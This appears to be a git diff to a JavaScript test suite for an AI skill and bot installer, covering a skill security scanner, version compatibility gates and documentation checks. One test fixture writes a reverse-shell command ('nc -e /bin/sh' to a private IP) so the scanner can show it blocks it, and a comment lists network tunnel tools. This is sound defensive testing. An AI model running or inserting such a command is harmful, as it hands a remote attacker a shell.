@@ -22,6 +22,7 @@ import { fileURLToPath } from 'node:url';
 
 import {
   buildCatalog,
+  installFromRepo,
   scanSkillDirSecurity,
   linkSkillToOtherClis,
 } from '../install-skills.mjs';
@@ -35,6 +36,7 @@ import { initKbVault } from '../init-kb-vault.mjs';
 import { runPreflight } from '../preflight.mjs';
 import {
   detectDsBotRuntimeStatus,
+  detectDshHostVersion,
   detectPluginCompatibility,
   findDshProfilePackageDirs,
   detectDualSkillCopies,
@@ -42,7 +44,7 @@ import {
 } from '../lib/paths.mjs';
 import { verifyStep } from '../lib/heal.mjs';
 import { verifyStepObjective } from '../state-ctl.mjs';
-import { checkUpdates, runSelfUpdate } from '../update.mjs';
+import { applyUpdate, checkUpdates, runSelfUpdate } from '../update.mjs';
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const REPO_ROOT = path.resolve(__dirname, '..', '..');
@@ -117,12 +119,41 @@ test('W316-1: 真实 SKILL.lock 白名单与 16 分册 A 类对齐 + 安全扫�
     assert.equal(badRes.ok, false);
     assert.ok(badRes.findings.length >= 2, '恶意命令与 secrets.json 均应命中扫描');
 
+    // P1-1 回归：video-shotcraft / lieflat-less-ai-tone 真实 BY-NC 许可文本不得被 net-tunnel-tool 误拦，且 installFromRepo 成功
+    const vsRepo = path.join(tmp, 'vs-repo');
+    const vsSkill = path.join(vsRepo, 'video-shotcraft');
+    fs.mkdirSync(path.join(vsSkill, 'references'), { recursive: true });
+    fs.writeFileSync(path.join(vsSkill, 'SKILL.md'), '# video-shotcraft\n', 'utf8');
+    fs.writeFileSync(
+      path.join(vsSkill, 'references', 'final-review.md'),
+      '- CC BY 是否附可用于发布的署名，未知/BY-NC 许可是否被排除；处理后是否更新记录；\nLicensed under CC BY-NC 4.0.\n',
+      'utf8'
+    );
+    const vsScan = scanSkillDirSecurity(vsSkill);
+    assert.equal(vsScan.ok, true, `含 BY-NC 许可文本不应命中安全扫描：${JSON.stringify(vsScan.findings)}`);
+    const vsEntry = catalog.find((e) => e.skill === 'video-shotcraft');
+    const vsDest = path.join(tmp, 'vs-dest');
+    const vsInstall = installFromRepo(vsEntry, vsRepo, { dir: vsDest });
+    assert.equal(vsInstall.ok, true, `video-shotcraft installFromRepo 必须通过：${JSON.stringify(vsInstall)}`);
+    assert.equal(fs.existsSync(path.join(vsDest, 'video-shotcraft', 'SKILL.md')), true);
+
+    // 真实命令位置 nc / rclone / ncat / socat 仍必须拦截
+    const ncDir = path.join(tmp, 'nc-skill');
+    fs.mkdirSync(ncDir, { recursive: true });
+    fs.writeFileSync(path.join(ncDir, 'shell.sh'), '#!/bin/sh\necho ok; nc -e /bin/sh 10.0.0.1 4444\n', 'utf8');
+    const ncScan = scanSkillDirSecurity(ncDir);
+    assert.equal(ncScan.ok, false, '真实命令位置 nc -e 必须被拦截');
+    assert.ok(ncScan.findings.some((f) => f.rule === 'net-tunnel-tool'));
+
     const fakeHome = path.join(tmp, 'home');
     fs.mkdirSync(path.join(fakeHome, '.claude'), { recursive: true });
     fs.mkdirSync(path.join(fakeHome, '.codex'), { recursive: true });
+    fs.mkdirSync(path.join(fakeHome, '.dsh'), { recursive: true });
+    // P2-13：即使 .dsh 存在，也不再向 ~/.dsh/skills 建软链（避免与 ~/.agents/skills rank=500 冲突重复）
     // 故意不创建 .opencode，验证不会凭空污染未装 CLI
     const linked = linkSkillToOtherClis('safe-skill', safeDir, { homeDir: fakeHome });
     assert.deepEqual(linked.map((x) => x.cli).sort(), ['claude', 'codex']);
+    assert.equal(fs.existsSync(path.join(fakeHome, '.dsh', 'skills')), false);
     assert.equal(fs.existsSync(path.join(fakeHome, '.opencode')), false);
     assert.equal(fs.lstatSync(path.join(fakeHome, '.claude', 'skills', 'safe-skill')).isSymbolicLink(), true);
   } finally {
@@ -447,7 +478,7 @@ test('W316-7: secret.mjs set --stdin 与 --from-env 免交互写入且零明文�
   }
 });
 
-test('W316-8: bot-roster.json workbenchBotName 对齐与 docs/images/xpan-mcp/ 11 张 PNG 完整性', () => {
+test('W316-8: bot-roster.json workbenchBotName 对齐与 docs/images/xpan-mcp/ 13 张 PNG 及 04l 完整性', () => {
   const roster = JSON.parse(readRepo('templates/bot-roster.json'));
   const allBots = (roster.tiers || []).flatMap((t) => t.bots || []);
   const publicBots = allBots.filter((b) => b.sync === 'public');
@@ -462,17 +493,23 @@ test('W316-8: bot-roster.json workbenchBotName 对齐与 docs/images/xpan-mcp/ 1
   assert.match(roster.permissionDefaults.policy, /设置 → Team（团队） → Bots/);
   assert.match(roster.sharedDoctrine.text, /ask_user/);
 
-  // 11 张 XPAN MCP PNG 真实存在且为合法 PNG 头
+  // P2-10：消除 04h 重号，确认旧 04h-xpan-mcp-key-guide.md 已移除，04h-bases 与 04l-xpan-mcp 共存不冲突
+  assert.equal(fs.existsSync(path.join(REPO_ROOT, 'references/04h-xpan-mcp-key-guide.md')), false);
+  assert.equal(fs.existsSync(path.join(REPO_ROOT, 'references/04h-bases-knowledge-overview.md')), true);
+
+  // 13 张 XPAN MCP PNG（PC 7 + 手机 6，含第 4 步管理页接入地址复制图）真实存在且为合法 PNG 头
   const expectedPngs = [
     'docs/images/xpan-mcp/01-open-mine.png',
     'docs/images/xpan-mcp/02-dialog-generate.png',
     'docs/images/xpan-mcp/03-dialog-copy.png',
+    'docs/images/xpan-mcp/03b-dialog-copy-url.png',
     'docs/images/xpan-mcp/04-dialog-manage.png',
     'docs/images/xpan-mcp/05-dialog-reset-confirm.png',
     'docs/images/xpan-mcp/06-guide-dialog.png',
     'docs/images/xpan-mcp/mobile-01-open-mine.png',
     'docs/images/xpan-mcp/mobile-02-dialog-generate.png',
     'docs/images/xpan-mcp/mobile-03-dialog-copy.png',
+    'docs/images/xpan-mcp/mobile-03b-dialog-copy-url.png',
     'docs/images/xpan-mcp/mobile-04-dialog-manage.png',
     'docs/images/xpan-mcp/mobile-05-dialog-reset-confirm.png',
   ];
@@ -484,35 +521,55 @@ test('W316-8: bot-roster.json workbenchBotName 对齐与 docs/images/xpan-mcp/ 1
     assert.equal(head.equals(PNG_SIG), true, `${rel} 不是合法 PNG 文件`);
   }
 
-  // 04h 引用的图片链接全部真实存在
-  const g04h = readRepo('references/04h-xpan-mcp-key-guide.md');
-  const imgRefs = [...g04h.matchAll(/!\[[^\]]*\]\(([^)]+)\)/g)].map((m) => m[1]);
-  assert.equal(imgRefs.length, 11, '04h 应嵌入全部 11 张红框指引图');
+  // 04l 引用的 13 张图片链接全部真实存在，且含 06-guide-dialog 防误点警示
+  const g04l = readRepo('references/04l-xpan-mcp-key-guide.md');
+  const imgRefs = [...g04l.matchAll(/!\[[^\]]*\]\(([^)]+)\)/g)].map((m) => m[1]);
+  assert.equal(imgRefs.length, 13, '04l 应嵌入全部 13 张红框指引图');
   for (const ref of imgRefs) {
     const resolved = path.resolve(REPO_ROOT, 'references', ref);
-    assert.ok(fs.existsSync(resolved), `04h 存在死图链：${ref}`);
+    assert.ok(fs.existsSync(resolved), `04l 存在死图链：${ref}`);
   }
+  assert.match(g04l, /严禁照该段点「一键复制」/);
 });
 
-test('W316-9: 四语 README、18b、22、04g/04h 与真实菜单路径文档契约防回归', () => {
-  // 1. 四语 README：仅 1 次 banner、无重复头、计数对齐 34、无每周版本演进残留
+test('W316-9: 四语 README、18b、22、04g/04l 与真实菜单路径及官方下载入口文档契约防回归', () => {
+  // 1. 四语 README：仅 1 次 banner、无重复头、计数对齐 34、含官方 DSH 下载页 URL、无每周版本演进残留
   for (const file of ['README.md', 'README.en.md', 'README.ja.md', 'README.ko.md']) {
     const text = readRepo(file);
     const bannerMatches = text.match(/docs\/images\/banner(?:-intl)?\.svg/g) || [];
     assert.equal(bannerMatches.length, 1, `${file} 必须且只能出现 1 次顶部 Banner，实际 ${bannerMatches.length} 次`);
     assert.ok(text.trimStart().startsWith('<div align="center">'), `${file} 顶部不得出现残块，应以 Banner 开头`);
     assert.match(text, /34/, `${file} references/ 分册数应更新为 34`);
+    assert.match(text, /https:\/\/www\.deepseek\.com\/harness\//, `${file} 应包含经核实的官方 DeepSeek Harness 下载页`);
+    assert.match(text, /04l-xpan-mcp-key-guide\.md/, `${file} 应更新 XPAN MCP 图文引用至 04l`);
+    assert.doesNotMatch(text, /04h-xpan-mcp-key-guide\.md/, `${file} 不得残留旧 04h-xpan-mcp-key-guide.md 链接`);
     assert.doesNotMatch(text, /每周版本演进检查|weekly upstream version review|週次の上流バージョン確認|주간 상위 버전 점검/i);
     // 允许官方 Android APK 下载链接，但禁止桌面安装/覆盖指引指向 Fei-Craft/DS-Bot/releases 根目录
     assert.doesNotMatch(text, /\[Releases\]\(https:\/\/github\.com\/Fei-Craft\/DS-Bot\/releases\)/);
   }
 
-  // 2. 18b 契约：不强制改名、不含旧路径、阶段 7 后置扫码取 ID 与定时任务
+  // 2. 18b / 18 / 00 / 02 / 14 / 16 契约
   const s18b = readRepo('references/18b-prompt-stage2.md');
   assert.doesNotMatch(s18b, /把你自己的名字改成「XXX」/);
   assert.match(s18b, /init-kb-vault\.mjs/);
   assert.match(s18b, /schedule_create/);
   assert.match(s18b, /ego-lite/);
+  assert.match(s18b, /--bilibili-mid/);
+  assert.match(s18b, /platforms\.overrides/);
+
+  const s00 = readRepo('references/00-deployment-fork.md');
+  assert.doesNotMatch(s00, /--bots-json/, '00 分册不得再残留无效的 --bots-json 参数');
+  assert.match(s00, /--evidence/);
+  assert.match(s00, /https:\/\/www\.deepseek\.com\/harness\//);
+
+  const s02 = readRepo('references/02-dsbot-setup-and-upgrade.md');
+  assert.match(s02, /https:\/\/www\.deepseek\.com\/harness\//);
+
+  const s14 = readRepo('references/14-team-bootstrap-execution.md');
+  assert.match(s14, /core5.*5 位.*full11.*11 位/);
+
+  const s16 = readRepo('references/16-skill-attachment-matrix.md');
+  assert.match(s16, /<技能目录>\/SKILL\.md/);
 
   // 3. 22 契约：可执行模板代码块内跨平台纯 Node CLI，零 Bash 命令管道 xargs / TOKEN="$(
   const s22 = readRepo('references/22-scheduled-task-templates.md');
@@ -521,13 +578,13 @@ test('W316-9: 四语 README、18b、22、04g/04h 与真实菜单路径文档契�
   assert.match(tplBlocks, /bin\/wb\.mjs" works queue --undispatched/);
   assert.match(tplBlocks, /bin\/wb\.mjs" works dispatch/);
 
-  // 4. 04g / 04h 契约：先收 URL 后安全卡片、禁点一键复制给 AI 自动配置
+  // 4. 04g / 04l 契约：先收 URL 后安全卡片、禁点一键复制给 AI 自动配置
   const s04g = readRepo('references/04g-xpan-mcp-setup.md');
-  const s04h = readRepo('references/04h-xpan-mcp-key-guide.md');
-  assert.match(s04g, /04h-xpan-mcp-key-guide\.md/);
-  assert.match(s04g, /先.*URL.*再.*request_secret|先收.*接入地址.*再/s);
-  assert.match(s04h, /仅复制密钥/);
-  assert.match(s04h, /一键复制给 AI 自动配置/);
+  const s04l = readRepo('references/04l-xpan-mcp-key-guide.md');
+  assert.match(s04g, /04l-xpan-mcp-key-guide\.md/);
+  assert.match(s04g, /先发接入地址 URL.*再弹安全卡片|先.*URL.*再.*request_secret/s);
+  assert.match(s04l, /仅复制密钥/);
+  assert.match(s04l, /一键复制给 AI 自动配置/);
 
   // 5. 真实菜单词：14 / 16 / 17-playbook/dsbot/permissions.md 全部改用「设置 → Team（团队） → Bots」
   for (const rel of [
@@ -555,11 +612,34 @@ test('W316-10: ds-bot 运行态动态检测全分支 + CLI --check-dsbot-runtime
 
     const baseOpts = { homeDir: fakeHome, env: { DSH_HOME: fakeDsh }, platform: 'win32' };
 
-    // 1. not_installed
+    // 1. not_installed（且 state-ctl s1-install 必须拦下，防 P1-2 放行空环境）
     const r0 = detectDsBotRuntimeStatus(baseOpts);
     assert.equal(r0.status, 'not_installed');
     assert.equal(r0.ok, false);
     assert.equal(r0.needsRestart, false);
+    const cliEnvEarly = { ...process.env, HOME: fakeHome, USERPROFILE: fakeHome, DSH_HOME: fakeDsh };
+    const stateCtlScriptEarly = path.join(REPO_ROOT, 'scripts', 'state-ctl.mjs');
+    const stateFileEarly = path.join(fakeHome, '.dsbot-hive', 'state-not-installed.json');
+    execFileSync(process.execPath, [stateCtlScriptEarly, 'init', '--state-file', stateFileEarly], { env: cliEnvEarly, encoding: 'utf8' });
+    execFileSync(process.execPath, [stateCtlScriptEarly, 'verify-and-advance', '--step', 's0-probe', '--state-file', stateFileEarly], {
+      env: cliEnvEarly,
+      encoding: 'utf8',
+    });
+    let s1NotInstalledErr = null;
+    try {
+      execFileSync(
+        process.execPath,
+        [stateCtlScriptEarly, 'verify-and-advance', '--step', 's1-install', '--state-file', stateFileEarly],
+        { env: cliEnvEarly, encoding: 'utf8', stdio: ['ignore', 'pipe', 'pipe'] }
+      );
+    } catch (e) {
+      s1NotInstalledErr = e;
+    }
+    assert.ok(s1NotInstalledErr, 'P1-2：ds-bot 根本未安装时 s1-install 必须阻断退出非 0');
+    const s1NotInstalledJson = JSON.parse(String(s1NotInstalledErr.stdout || '{}'));
+    assert.equal(s1NotInstalledJson.ok, false);
+    assert.equal(s1NotInstalledJson.verified, false);
+    assert.match(String(s1NotInstalledJson.detail || ''), /not_installed|未在 DeepSeek Harness/);
 
     // 2. version_too_old
     fs.mkdirSync(dsBotDir, { recursive: true });
@@ -588,10 +668,11 @@ test('W316-10: ds-bot 运行态动态检测全分支 + CLI --check-dsbot-runtime
     assert.match(rNoLock.nextAction, /系统托盘/);
     assert.match(rNoLock.nextAction, /退出 DeepSeek Harness/);
 
-    // 4. 存活 state.lock + 版本一致 + 无待重载标记 → active_ready（不要求重启、不要求退托盘、无需重新登录）
+    // 4. 存活 state.lock + pidStart 一致 + 版本一致 + 无待重载标记 → active_ready
+    // P2-3：无本地凭据文件时 authStatus='unverified'、needsRelogin=null（不虚假承诺无需重登）；写入凭据后变为 detected / false
     fs.writeFileSync(
       path.join(botHome, 'state.lock'),
-      JSON.stringify({ pid: process.pid, host: 'test', since: Date.now() }),
+      JSON.stringify({ pid: process.pid, host: 'test', token: 'tok-abc', pidStart: 'Tue Dec 15 11:39:31 2026', since: Date.now() }),
       'utf8'
     );
     fs.writeFileSync(
@@ -599,13 +680,60 @@ test('W316-10: ds-bot 运行态动态检测全分支 + CLI --check-dsbot-runtime
       JSON.stringify({ version: 1, lastSeenVersion: '0.4.13', mainBotIds: ['main-1'], bots: { 'main-1': {} } }),
       'utf8'
     );
-    const rActive = detectDsBotRuntimeStatus({ ...baseOpts, isPidAlive: (pid) => pid === process.pid });
+    const rActiveUnverified = detectDsBotRuntimeStatus({
+      ...baseOpts,
+      isPidAlive: (pid) => pid === process.pid,
+      getPidStart: () => 'Tue Dec 15 11:39:31 2026',
+    });
+    assert.equal(rActiveUnverified.status, 'active_ready');
+    assert.equal(rActiveUnverified.ok, true);
+    assert.equal(rActiveUnverified.needsRestart, false);
+    assert.equal(rActiveUnverified.authStatus, 'unverified');
+    assert.equal(rActiveUnverified.needsRelogin, null);
+    assert.equal(rActiveUnverified.lockIdentityVerified, true);
+    assert.equal(rActiveUnverified.lockHasToken, true);
+    assert.equal(rActiveUnverified.lockAlive, true);
+    assert.match(rActiveUnverified.nextAction, /无需重启/);
+
+    // 写入本地凭据文件 → authStatus='detected', needsRelogin=false
+    fs.writeFileSync(path.join(fakeDsh, '.credentials.yaml'), 'provider: ok\n', 'utf8');
+    const rActive = detectDsBotRuntimeStatus({
+      ...baseOpts,
+      isPidAlive: (pid) => pid === process.pid,
+      getPidStart: () => 'Tue Dec 15 11:39:31 2026',
+    });
     assert.equal(rActive.status, 'active_ready');
     assert.equal(rActive.ok, true);
-    assert.equal(rActive.needsRestart, false);
+    assert.equal(rActive.authStatus, 'detected');
     assert.equal(rActive.needsRelogin, false);
-    assert.equal(rActive.lockAlive, true);
-    assert.match(rActive.nextAction, /无需重启/);
+
+    // P2-2：PID 被复用到另一个启动时间的进程（pidStart 不匹配）→ 判定过期锁，restart_required
+    const rPidReused = detectDsBotRuntimeStatus({
+      ...baseOpts,
+      isPidAlive: (pid) => pid === process.pid,
+      getPidStart: () => 'Wed Dec 16 09:00:00 2026',
+    });
+    assert.equal(rPidReused.status, 'restart_required');
+    assert.equal(rPidReused.ok, false);
+    assert.equal(rPidReused.lockAlive, false);
+    assert.equal(rPidReused.lockIdentityVerified, false);
+    assert.match(rPidReused.reasons.join(' '), /pidStart|PID 复用/);
+
+    // P2-2：无 pidStart 且心跳陈旧超过 lockStaleMs → 判定陈旧锁，restart_required
+    fs.writeFileSync(
+      path.join(botHome, 'state.lock'),
+      JSON.stringify({ pid: process.pid, host: 'test', token: 'tok-abc', since: Date.now() - 600_000 }),
+      'utf8'
+    );
+    const rStale = detectDsBotRuntimeStatus({
+      ...baseOpts,
+      isPidAlive: (pid) => pid === process.pid,
+      nowMs: Date.now() + 600_000,
+      lockStaleMs: 60_000,
+    });
+    assert.equal(rStale.status, 'restart_required');
+    assert.equal(rStale.lockAlive, false);
+    assert.equal(rStale.lockHeartbeatStale, true);
 
     // 5. 存在 bot/update.json 待重载升级标记 → restart_required
     fs.writeFileSync(
@@ -925,5 +1053,199 @@ test('W316-13: 升级顺序铁律与闪退官方恢复指引在 README 四语与
   for (const rel of ['README.md', 'README.en.md', 'README.ja.md', 'README.ko.md']) {
     const text = readRepo(rel);
     assert.match(text, /--check-plugin-compat/, `${rel} 应同步接入 --check-plugin-compat 检测`);
+  }
+});
+
+test('W316-14: P1-3 CLI-only/RC 预发布版本全入口一致 + P2-4 profile 分级 + P2-5/6/14/15 门禁闭环', async () => {
+  const tmp = makeTemp('w316-p13-compat-');
+  try {
+    const fakeHome = path.join(tmp, 'home');
+    const fakeDsh = path.join(tmp, 'dsh');
+    const webProf = path.join(fakeDsh, 'profiles', 'web');
+    const botHome = path.join(fakeDsh, 'bot');
+    fs.mkdirSync(fakeHome, { recursive: true });
+    fs.mkdirSync(path.join(webProf, 'node_modules', 'ds-bot'), { recursive: true });
+    fs.mkdirSync(path.join(webProf, 'node_modules', 'dsh-growth-workbench'), { recursive: true });
+    fs.mkdirSync(botHome, { recursive: true });
+
+    // 1. CLI-only（无 runtime.json）：通过 runCmd('dsh', ['--version']) 回落 0.3.0-rc.2（保留预发布号）
+    fs.writeFileSync(
+      path.join(webProf, 'package.json'),
+      JSON.stringify({
+        dsh: { profile: { bundles: ['@deepseek-ai/dsh-base', 'ds-bot', 'dsh-growth-workbench'] } },
+        dependencies: { 'ds-bot': '0.4.13', 'dsh-growth-workbench': '0.2.4' },
+      }),
+      'utf8'
+    );
+    fs.writeFileSync(path.join(webProf, 'node_modules', 'ds-bot', 'package.json'), JSON.stringify({ name: 'ds-bot', version: '0.4.13' }), 'utf8');
+    fs.writeFileSync(
+      path.join(webProf, 'node_modules', 'dsh-growth-workbench', 'package.json'),
+      JSON.stringify({ name: 'dsh-growth-workbench', version: '0.2.4', engines: { dsh: '>=0.2.0 <0.3.0-0' } }),
+      'utf8'
+    );
+
+    const mockRunCmd = (bin, args = []) => {
+      if (bin === 'dsh' && args[0] === '--version') return { ok: true, stdout: '0.3.0-rc.2', stderr: '' };
+      if (bin === 'git' && args[0] === '--version') return { ok: true, stdout: 'git version 2.50.0', stderr: '' };
+      if (bin === 'sw_vers') return { ok: true, stdout: '15.2', stderr: '' };
+      return { ok: false, stdout: '', stderr: '' };
+    };
+
+    const hostVer = detectDshHostVersion({ platform: 'darwin', homeDir: fakeHome, env: { DSH_HOME: fakeDsh }, runCmd: mockRunCmd });
+    assert.equal(hostVer, '0.3.0-rc.2');
+
+    const cliCompat = detectPluginCompatibility({ platform: 'darwin', homeDir: fakeHome, env: { DSH_HOME: fakeDsh }, runCmd: mockRunCmd });
+    assert.equal(cliCompat.dshVersion, '0.3.0-rc.2');
+    assert.equal(cliCompat.ok, false);
+    assert.equal(cliCompat.activeProfile, 'web');
+    assert.ok(cliCompat.blocking.some((b) => b.code === 'E-PLUGIN-INCOMPATIBLE' && b.msg.includes('profile=web')));
+
+    const stage0Cli = await runPreflight({
+      stage: 0,
+      platform: 'darwin',
+      homeDir: fakeHome,
+      env: { DSH_HOME: fakeDsh },
+      runCmd: mockRunCmd,
+    });
+    assert.equal(stage0Cli.dsh.version, '0.3.0-rc.2', 'stage 0 dsh.version 必须保留 -rc.2 预发布号');
+    assert.equal(stage0Cli.pluginCompatibility.dshVersion, '0.3.0-rc.2');
+    assert.equal(stage0Cli.ok, false);
+
+    // P2-6：update.mjs apply 必须复用插件兼容闸门，阻断带病升级
+    const fakeWb = path.join(tmp, 'wb-target');
+    fs.mkdirSync(fakeWb, { recursive: true });
+    const updApplyBlocked = await applyUpdate({
+      target: fakeWb,
+      homeDir: fakeHome,
+      platform: 'darwin',
+      env: { DSH_HOME: fakeDsh },
+      runCmd: mockRunCmd,
+    });
+    assert.equal(updApplyBlocked.ok, false);
+    assert.equal(updApplyBlocked.blocked, true);
+    assert.equal(updApplyBlocked.code, 'E-PLUGIN-COMPAT-BLOCKED');
+
+    // 2. 精确 RC 预发布范围一致性：>=0.3.0-rc.3 拦截，0.3.0-rc.2 放行（stage 0 / stage 1 / checkUpdates / detectPluginCompatibility 四处完全一致）
+    const stateFile = path.join(fakeHome, '.dsbot-hive', 'state.json');
+    fs.mkdirSync(path.dirname(stateFile), { recursive: true });
+    fs.writeFileSync(stateFile, JSON.stringify({ completedSteps: ['s0-probe'] }), 'utf8');
+
+    fs.writeFileSync(
+      path.join(webProf, 'node_modules', 'dsh-growth-workbench', 'package.json'),
+      JSON.stringify({ name: 'dsh-growth-workbench', version: '0.3.0', engines: { dsh: '>=0.3.0-rc.3' } }),
+      'utf8'
+    );
+    const s0Rc3 = await runPreflight({ stage: 0, platform: 'darwin', homeDir: fakeHome, env: { DSH_HOME: fakeDsh }, runCmd: mockRunCmd });
+    const s1Rc3 = await runPreflight({
+      stage: 1,
+      platform: 'darwin',
+      homeDir: fakeHome,
+      env: { DSH_HOME: fakeDsh },
+      stateFile,
+      runCmd: mockRunCmd,
+      checkNetwork: async () => ({ npm: true, github: true }),
+    });
+    const updRc3 = checkUpdates({ homeDir: fakeHome, platform: 'darwin', env: { DSH_HOME: fakeDsh }, stateFile, runCmd: mockRunCmd });
+    assert.equal(s0Rc3.pluginCompatibility.ok, false, 'stage 0 对 >=0.3.0-rc.3 必须报不兼容');
+    assert.equal(s1Rc3.pluginCompatibility.ok, false, 'stage 1 对 >=0.3.0-rc.3 必须报不兼容');
+    assert.equal(updRc3.ok, false, 'update check 对 >=0.3.0-rc.3 必须报不兼容');
+
+    fs.writeFileSync(
+      path.join(webProf, 'node_modules', 'dsh-growth-workbench', 'package.json'),
+      JSON.stringify({ name: 'dsh-growth-workbench', version: '0.3.0', engines: { dsh: '0.3.0-rc.2' } }),
+      'utf8'
+    );
+    const s0Exact = await runPreflight({ stage: 0, platform: 'darwin', homeDir: fakeHome, env: { DSH_HOME: fakeDsh }, runCmd: mockRunCmd });
+    const s1Exact = await runPreflight({
+      stage: 1,
+      platform: 'darwin',
+      homeDir: fakeHome,
+      env: { DSH_HOME: fakeDsh },
+      stateFile,
+      runCmd: mockRunCmd,
+      checkNetwork: async () => ({ npm: true, github: true }),
+    });
+    const updExact = checkUpdates({ homeDir: fakeHome, platform: 'darwin', env: { DSH_HOME: fakeDsh }, stateFile, runCmd: mockRunCmd });
+    assert.equal(s0Exact.pluginCompatibility.ok, true, 'stage 0 对精确 0.3.0-rc.2 不得误报');
+    assert.equal(s1Exact.pluginCompatibility.ok, true, 'stage 1 对精确 0.3.0-rc.2 不得误报');
+    assert.equal(updExact.ok, true, 'update check 对精确 0.3.0-rc.2 不得误报');
+
+    // 3. P2-4：desktop 激活且兼容、未激活 web profile 有旧 ds-bot@0.3.10 → 不阻断主流程，仅出 warning 并标明 profile=web
+    const desktopProf = path.join(fakeDsh, 'profiles', 'desktop');
+    fs.mkdirSync(path.join(desktopProf, 'node_modules', 'ds-bot'), { recursive: true });
+    fs.writeFileSync(
+      path.join(desktopProf, 'package.json'),
+      JSON.stringify({ dsh: { profile: { bundles: ['@deepseek-ai/dsh-base', 'ds-bot'] } }, dependencies: { 'ds-bot': '0.4.13' } }),
+      'utf8'
+    );
+    fs.writeFileSync(path.join(desktopProf, 'node_modules', 'ds-bot', 'package.json'), JSON.stringify({ name: 'ds-bot', version: '0.4.13' }), 'utf8');
+    fs.writeFileSync(path.join(webProf, 'node_modules', 'ds-bot', 'package.json'), JSON.stringify({ name: 'ds-bot', version: '0.3.10' }), 'utf8');
+
+    const scopedOk = detectPluginCompatibility({ platform: 'darwin', homeDir: fakeHome, env: { DSH_HOME: fakeDsh }, runCmd: mockRunCmd });
+    assert.equal(scopedOk.activeProfile, 'desktop');
+    assert.equal(scopedOk.ok, true, '未激活 web profile 的旧插件不应阻断正常的 desktop profile');
+    assert.equal(scopedOk.blocking.length, 0);
+    assert.ok(scopedOk.warnings.some((w) => w.code === 'W-DSBOT-LEGACY-OTHER-PROFILE' && w.msg.includes('profile=web')));
+
+    // 切换激活 profile 为 web → 立即阻断并标明 profile=web
+    const scopedWebBlock = detectPluginCompatibility({
+      platform: 'darwin',
+      homeDir: fakeHome,
+      env: { DSH_HOME: fakeDsh, DSH_PROFILE: 'web' },
+      runCmd: mockRunCmd,
+    });
+    assert.equal(scopedWebBlock.activeProfile, 'web');
+    assert.equal(scopedWebBlock.ok, false);
+    assert.ok(scopedWebBlock.blocking.some((b) => b.code === 'E-DSBOT-LEGACY-MIX' && b.msg.includes('profile=web')));
+
+    // 4. P2-5：state-ctl s1-install 内嵌插件兼容阻断
+    fs.writeFileSync(
+      path.join(botHome, 'state.lock'),
+      JSON.stringify({ pid: process.pid, host: 'test', token: 'tok', since: Date.now() }),
+      'utf8'
+    );
+    const cliEnvWeb = { ...process.env, HOME: fakeHome, USERPROFILE: fakeHome, DSH_HOME: fakeDsh, DSH_PROFILE: 'web' };
+    const stateCtlScript = path.join(REPO_ROOT, 'scripts', 'state-ctl.mjs');
+    const stCompatFile = path.join(fakeHome, '.dsbot-hive', 'state-compat.json');
+    execFileSync(process.execPath, [stateCtlScript, 'init', '--state-file', stCompatFile], { env: cliEnvWeb, encoding: 'utf8' });
+    execFileSync(process.execPath, [stateCtlScript, 'verify-and-advance', '--step', 's0-probe', '--state-file', stCompatFile], {
+      env: cliEnvWeb,
+      encoding: 'utf8',
+    });
+    let s1CompatErr = null;
+    try {
+      execFileSync(
+        process.execPath,
+        [stateCtlScript, 'verify-and-advance', '--step', 's1-install', '--state-file', stCompatFile],
+        { env: cliEnvWeb, encoding: 'utf8', stdio: ['ignore', 'pipe', 'pipe'] }
+      );
+    } catch (e) {
+      s1CompatErr = e;
+    }
+    assert.ok(s1CompatErr, 'P2-5：激活 profile 存在旧版 ds-bot 混搭时 s1-install 必须阻断');
+    assert.match(String(s1CompatErr.stdout || ''), /E-DSBOT-LEGACY-MIX/);
+
+    // 5. P2-15：install-workbench.mjs --help 退出 0
+    const helpOut = execFileSync(process.execPath, [path.join(REPO_ROOT, 'scripts', 'install-workbench.mjs'), '--help'], {
+      encoding: 'utf8',
+    });
+    assert.match(helpOut, /--dest/);
+    assert.match(helpOut, /--configure-detect/);
+
+    // 6. P2-14：state-ctl.mjs VALUE_FLAGS 补全后漏传值不会被当成 'true' 绕过校验
+    let badFlagErr = null;
+    try {
+      execFileSync(
+        process.execPath,
+        [stateCtlScript, 'init', '--state-file', path.join(fakeHome, '.dsbot-hive', 'state-valflag.json'), '--deployment-mode'],
+        { env: cliEnvWeb, encoding: 'utf8', stdio: ['ignore', 'pipe', 'pipe'] }
+      );
+    } catch (e) {
+      badFlagErr = e;
+    }
+    assert.ok(badFlagErr, '漏传 --deployment-mode 值时应校验失败而非存成 "true"');
+    assert.doesNotMatch(String(badFlagErr.stderr || ''), /: true\b/);
+  } finally {
+    fs.rmSync(tmp, { recursive: true, force: true });
   }
 });
